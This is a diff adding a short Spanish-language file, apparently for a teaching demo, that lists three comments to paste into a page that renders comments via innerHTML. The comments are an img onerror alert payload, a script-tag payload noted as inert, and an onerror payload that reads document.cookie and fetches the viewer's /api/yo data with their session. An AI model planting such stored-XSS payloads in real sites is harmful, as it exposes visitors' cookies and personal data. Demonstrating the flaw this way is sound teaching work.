@@ -1,0 +1,10 @@
+Los comentarios que se pegan en la demo (uno por bloque):
+
+1. El del gancho. Salta un aviso en cada navegador que abre la página:
+<img src=x onerror="alert('Código de un comentario')">
+
+2. Con <script> no pasa nada (innerHTML no ejecuta los <script> que inserta):
+<script>alert('desde script')</script>
+
+3. Lo que puede hacer: leer las cookies que JavaScript puede leer y pedir datos con la sesión de quien lo ve.
+<img src=x onerror="fetch('/api/yo').then(r=>r.json()).then(yo=>{this.outerHTML='<pre>cookies que leo: '+document.cookie+'\nemail de quien lo lee: '+yo.email+'</pre>'})">
